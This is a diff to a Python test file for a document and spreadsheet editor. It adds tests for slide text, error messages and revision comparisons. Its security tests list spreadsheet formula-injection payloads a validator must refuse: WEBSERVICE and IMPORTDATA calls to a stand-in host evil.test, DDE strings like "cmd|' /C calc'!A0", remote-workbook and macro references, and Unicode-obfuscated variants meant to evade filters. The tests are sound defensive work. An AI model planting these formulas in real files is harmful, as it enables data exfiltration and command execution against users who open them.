@@ -12,8 +12,10 @@ import uuid
 import pytest
 from pydantic import BaseModel
 
+from eulen.services import diagrams
+from eulen.workspace import writer
 from eulen.workspace import writer_content as content
-from eulen.workspace.models import EditorKind
+from eulen.workspace.models import DocumentRevision, EditorKind
 
 DIAGRAM_BOUND = 20_000
 """`diagram_max_characters`'s default, which every write path passes."""
@@ -106,6 +108,20 @@ def test_slides_hold_titles_bullets_and_notes() -> None:
     assert parsed.slides[0].bullets == ("Point one", "Point two")
 
 
+def test_a_decks_plain_text_holds_its_speaker_notes() -> None:
+    """They are words the student wrote: a change to them alone is a change to the document."""
+    slides = [
+        {"title": "Cells", "bullets": ["They divide"], "notes": "Ask who has seen one."},
+        {"title": "Phases"},
+    ]
+    assert content.plain_text_of(EditorKind.SLIDES, {"slides": slides}).splitlines() == [
+        "[slide 1] Cells",
+        "- They divide",
+        "[notes] Ask who has seen one.",
+        "[slide 2] Phases",
+    ]
+
+
 def test_a_diagram_block_carries_its_raw_specification_not_a_render() -> None:
     """§16.4.1: "a diagram-as-code artifact can be corrected by the student, diffed in
     `document_revisions`, and re-rendered — an image cannot." The block therefore stores
@@ -185,6 +201,23 @@ def test_a_diagram_that_fails_validation_is_refused_with_its_position(
         )
     assert str(refused.value).startswith("block 2:")
     assert reason in str(refused.value)
+
+
+def test_a_refusal_says_where_and_what_without_the_words_at_fault() -> None:
+    """The client was sent the validating library's own text: every problem, the person's words at
+    each and a link to its documentation, 635 kilobytes for one document (2026-12-25)."""
+    paragraph = {"type": "paragraph", "runs": [{"text": "my own words", "bold": "maybe"}]}
+    with pytest.raises(content.ContentValidationError) as refused:
+        _validate(EditorKind.DOC, {"blocks": [paragraph] * 1_500})
+
+    message = str(refused.value)
+    assert message.startswith("blocks.0.paragraph.runs.0.bold: ")
+    assert "\n" not in message
+    assert not any(held in message for held in ("my own words", "maybe", "://"))
+
+    with pytest.raises(content.ContentValidationError) as refused:
+        _validate(EditorKind.DOC, {"blocks": [{"type": "x" * 10_000}]})
+    assert len(str(refused.value)) == diagrams.MAX_PROBLEM_CHARACTERS
 
 
 def test_the_configured_bound_is_the_one_applied() -> None:
@@ -367,6 +400,7 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         'IMPORTDATA("http://evil.test")',
         'IMPORTHTML("http://evil.test","table",1)',
         'IMPORTFEED("http://evil.test")',
+        'IMPORTRANGE("http://evil.test","A1")',
         'STOCKHISTORY("MSFT",1,2)',
         # Reach the shell or another process.
         'CALL("kernel32","x")',
@@ -375,9 +409,21 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         "cmd|' /C calc'!A0",
         'DDE("cmd","x")',
         'RTD("prog","srv","topic")',
-        # Read another workbook.
+        "cmd|topic!item",
+        "cmd | 'calc' ! A0",
+        # Read another workbook, or run a macro kept in one.
         "[book.xlsx]Sheet1!A1",
         "'[book.xlsx]Sheet 1'!$A$1",
+        r"'C:\files\book.xlsx'!name",
+        r"\\evil.test\share\book.xlsx!name",
+        "'https://evil.test/book.xlsx'!name",
+        "[book.xlsm]!run()",
+        "'https://evil.test/[book.xlsm]S'!run(1)",
+        # Behind a tab's name or a range's first cell, and handed to a function that calls it.
+        'Sheet1!WEBSERVICE("http://evil.test")',
+        'A1:WEBSERVICE("http://evil.test")',
+        'A1 WEBSERVICE("http://evil.test")',
+        "MAP(A1:A3,_xleta.WEBSERVICE)",
         # Nested inside a safe call, and behind the prefixes Excel adds itself.
         'SUM(A1,HYPERLINK("http://evil.test"))',
         'IF(A1>0,WEBSERVICE("http://x"),0)',
@@ -393,8 +439,10 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         "WEBSERVICE" + chr(0x00AD) + '("http://evil.test")',
         "WEBSERVICE" + chr(0x3000) + '("http://evil.test")',
         '_xlfn. _xlws. WEBSERVICE ("http://evil.test")',
+        '_xlfn._xlws.WEBSERVICE("http://evil.test")',
         '@@WEBSERVICE("http://evil.test")',
         'IF(A1>0, HYPERLINK ("http://evil.test"), 0)',
+        '\'a"b\'!A1+WEBSERVICE ("http://evil.test")',
         # A character XML refuses, which the writer removes before saving: checked on the
         # stored spelling it was a name the check never read, written back as the real call.
         "WEB" + chr(0xFFFE) + 'SERVICE("http://evil.test")',
@@ -425,6 +473,15 @@ def test_a_formula_that_reaches_out_or_cannot_be_parsed_is_refused(formula: str)
         "ROUND(A1,2)",
         "A1+B1*2",
         "100*(1+0.15)",
+        "SUM (A1, B1)",
+        "SUM(A1:INDEX(A1:A9,5))",
+        # Another tab, whose name may hold what means something outside it.
+        "'My tab'!A1:B2",
+        "'It''s | mine'!A1",
+        "SUM(Sheet1:Sheet3!A1)",
+        "A1:B2 'My tab'!B1:C3",
+        # A value named like a refused function calls nothing.
+        "LET(call,A1,call*2)",
         'A1&" x"',
         'CONCATENATE("a","b")',
         'TEXT(A1,"0.00")',
@@ -602,3 +659,43 @@ def test_a_whole_float_and_the_equal_int_are_one_cell_value() -> None:
     assert content.foreign_unit(sent_back, stored, proposed) is None
     assert content.foreign_unit(as_number, stored, proposed) == "cell C1 of tab 'Data'"
     assert content.foreign_unit(rounded, stored, proposed) == "cell D1 of tab 'Data'"
+
+
+def test_what_counts_as_a_change_to_stored_content() -> None:
+    """A boolean is not the number Python calls it equal to; a whole float is the int it equals,
+    and the order keys are written in says nothing."""
+
+    def holding(value: object) -> dict[str, object]:
+        return {"sheets": [{"name": "Data", "cells": {"A1": {"value": value}}}]}
+
+    assert content.differs(holding(1), holding(True))
+    assert content.differs(holding(False), holding(0))
+    assert content.differs(holding(1), holding(2))
+    assert not content.differs(holding(1), holding(1.0))
+    assert not content.differs({"a": 1, "b": [2]}, {"b": [2], "a": 1})
+
+
+def _revision(lines: list[str]) -> DocumentRevision:
+    """A document of these lines, a thousand to a code block."""
+    blocks = [
+        {"type": "code", "text": "\n".join(lines[start : start + 1_000])}
+        for start in range(0, len(lines), 1_000)
+    ]
+    return DocumentRevision(id=uuid.uuid4(), content={"blocks": blocks})
+
+
+def test_a_long_document_with_one_changed_line_is_compared() -> None:
+    lines = [f"line {number}" for number in range(20_000)]
+    before, after = _revision(lines), _revision([*lines[:9_000], "changed", *lines[9_001:]])
+    assert "\n+changed" in writer._unified(EditorKind.DOC, before, after)
+
+
+@pytest.mark.parametrize("distinct", [150, 10_000])
+def test_a_comparison_that_would_run_for_minutes_is_refused(distinct: int) -> None:
+    """Every other line changed, between lines that repeat and between lines that do not."""
+    before, after = (
+        _revision([line for n in range(10_000) for line in (f"line {n % distinct}", changed)])
+        for changed in ("before", "after")
+    )
+    with pytest.raises(content.ContentTooLargeError):
+        writer._unified(EditorKind.DOC, before, after)
